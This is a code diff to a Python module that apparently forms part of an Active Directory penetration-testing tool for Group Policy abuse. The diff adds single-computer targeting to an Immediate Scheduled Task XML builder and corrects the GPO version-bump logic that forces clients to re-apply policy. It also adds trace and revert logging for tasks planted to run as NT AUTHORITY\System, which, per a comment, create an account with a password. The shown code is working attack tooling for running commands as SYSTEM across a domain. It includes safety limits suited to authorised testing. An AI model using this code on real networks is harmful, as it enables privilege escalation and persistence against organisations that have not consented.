@@ -73,9 +73,42 @@ def _default_mod_date() -> str:
     return (datetime.now() - timedelta(days=30)).strftime("%Y-%m-%d %H:%M:%S")
 
 
+#: The two ways a GPP item-level ``FilterComputer`` matches a computer name
+#: (MS-GPPREF 2.3.2). NetBIOS is the default; a dotted name is treated as DNS.
+_FILTER_COMPUTER_TYPES: frozenset[str] = frozenset({"NETBIOS", "DNS"})
+
+
+def _filter_computer_element(name: str, filter_type: str) -> str:
+    """The ``<Filters>`` block scoping an item to EXACTLY ONE computer.
+
+    Item-level targeting (Group Policy Preferences) restricts the preference to
+    the matching computer, so a planted task runs on that one host and NOT on
+    every computer the GPO applies to. This is the safety floor for planting on
+    a client estate; :func:`build_immediate_task_xml` requires it.
+    """
+    cleaned = str(name or "").strip()
+    if not cleaned:
+        raise ValueError(
+            "an Immediate Scheduled Task must be item-level-targeted to one named "
+            "computer (filter_computer); planting without a FilterComputer would run "
+            "on every computer the GPO applies to"
+        )
+    ftype = str(filter_type or "").strip().upper()
+    if ftype not in _FILTER_COMPUTER_TYPES:
+        raise ValueError(f"filter_computer_type must be one of {_FILTER_COMPUTER_TYPES}")
+    return (
+        "<Filters>"
+        f'<FilterComputer bool="AND" not="0" '
+        f'name="{_xml_escape(cleaned, {chr(34): "&quot;"})}" type="{ftype}"/>'
+        "</Filters>"
+    )
+
+
 def build_immediate_task_xml(
     *,
     command: str,
+    filter_computer: str,
+    filter_computer_type: str = "NETBIOS",
     name: str | None = None,
     description: str | None = None,
     powershell: bool = False,
@@ -169,7 +202,10 @@ def build_immediate_task_xml(
         f"<EndBoundary>%LocalTimeXmlEx%</EndBoundary>"
         f"<Enabled>true</Enabled>"
         f"</TimeTrigger></Triggers>"
-        f"</Task></Properties></ImmediateTaskV2>"
+        f"</Task></Properties>"
+        # Item-level targeting: the task is scoped to EXACTLY ONE computer.
+        f"{_filter_computer_element(filter_computer, filter_computer_type)}"
+        f"</ImmediateTaskV2>"
         f"</ScheduledTasks>"
     )
     return body
@@ -267,10 +303,11 @@ def compute_next_machine_version(current: int) -> int:
     """Return the new ``versionNumber`` after bumping the *machine* half.
 
     The ``versionNumber`` LDAP attribute on a groupPolicyContainer encodes
-    two 16-bit counters: the low word is the user-side version, the high word
-    is the machine-side version. Bumping the machine side adds 1 to the low
-    word in pyGPOAbuse terms (their formula ``version + 1``) — this matches
-    real GP client behavior where any change forces a re-apply.
+    two 16-bit counters: the LOW word is the computer-side version and the
+    HIGH word is the user-side version (``131073`` is user 2, computer 1).
+    Adding 1 advances the computer half, which is the half the Group Policy
+    client compares for the computer configuration. ``gpt.ini`` carries the
+    same number; the two must agree or the client reports a version mismatch.
 
     Args:
         current: Existing versionNumber attribute (0 if unset).
@@ -281,3 +318,97 @@ def compute_next_machine_version(current: int) -> int:
     if current < 0:
         raise ValueError(f"current versionNumber must be >= 0, got {current}")
     return current + 1
+
+
+# ---------------------------------------------------------------------------
+# Decision-log lines (debug level, greppable, never a secret)
+# ---------------------------------------------------------------------------
+
+#: One prefix per stage of the step, so a failed run is read from the trace:
+#: ``grep -aE 'gpo-(plant|refresh|poll|giveup|revert) ' adscan.trace.log``.
+TRACE_PLANT = "gpo-plant"
+TRACE_REFRESH = "gpo-refresh"
+TRACE_POLL = "gpo-poll"
+TRACE_GIVEUP = "gpo-giveup"
+TRACE_REVERT = "gpo-revert"
+
+#: The principal every planted computer-side task runs as (see the builder).
+PLANTED_TASK_PRINCIPAL = "NT AUTHORITY\\System"
+
+_GPT_INI_VERSION_VALUE_RE = re.compile(rb"=\s*([0-9]+)")
+
+
+def gpt_ini_version(content: bytes | None) -> int | None:
+    """The version a ``gpt.ini`` body carries (``None`` when it has none)."""
+    match = _GPT_INI_VERSION_VALUE_RE.search(bytes(content or b""))
+    return int(match.group(1)) if match else None
+
+
+def split_gpo_version(version: int | None) -> str:
+    """``<value>(user=<high word>,computer=<low word>)`` for a log line."""
+    if version is None:
+        return "unread"
+    value = int(version)
+    return f"{value}(user={value >> 16},computer={value & 0xFFFF})"
+
+
+def _log_safe(value: object) -> str:
+    """A value for a console-rendered debug line: square brackets would be
+    read as markup and the whole line dropped, so they become parentheses."""
+    return str(value if value is not None else "unset").replace("[", "(").replace("]", ")")
+
+
+def plant_trace_line(
+    *,
+    gpo_id: str,
+    gpt_ini_before: int | None,
+    gpt_ini_after: int | None,
+    ldap_version_before: int | None,
+    ldap_version_after: int | None,
+    extensions_before: str | None,
+    extensions_after: str | None,
+    xml_path: str,
+    xml_bytes: int,
+    task_name: str,
+    filter_computer: str,
+    filter_computer_type: str,
+) -> str:
+    """What the plant wrote: versions, extension names, the item file, the task.
+
+    Never the command: it carries the password of the account the task creates.
+    """
+    return (
+        f"{TRACE_PLANT} gpo={_log_safe(gpo_id)} "
+        f"gpt_ini_version={split_gpo_version(gpt_ini_before)} -> {split_gpo_version(gpt_ini_after)} "
+        f"ldap_version={split_gpo_version(ldap_version_before)} -> {split_gpo_version(ldap_version_after)} "
+        f"machine_extensions={_log_safe(extensions_before)} -> {_log_safe(extensions_after)} "
+        f"item_file={_log_safe(xml_path)} item_bytes={int(xml_bytes)} "
+        f"task={_log_safe(task_name)} principal={PLANTED_TASK_PRINCIPAL} "
+        f"item_target={_log_safe(filter_computer_type)}:{_log_safe(filter_computer)}"
+    )
+
+
+def revert_trace_line(
+    *,
+    what: str,
+    gpo_id: str,
+    before: object,
+    after: object,
+    expected: object,
+    confirmed: bool,
+    extensions_before: str | None = None,
+    extensions_after: str | None = None,
+) -> str:
+    """What a version restore changed (``what`` is ``gpt_ini`` or ``ldap``)."""
+
+    def _version(value: object) -> str:
+        return split_gpo_version(value) if isinstance(value, int) or value is None else _log_safe(value)
+
+    line = (
+        f"{TRACE_REVERT} {what} gpo={_log_safe(gpo_id)} "
+        f"version={_version(before)} -> {_version(after)} expected={_version(expected)} "
+        f"confirmed={bool(confirmed)}"
+    )
+    if what == "ldap":
+        line += f" machine_extensions={_log_safe(extensions_before)} -> {_log_safe(extensions_after)}"
+    return line
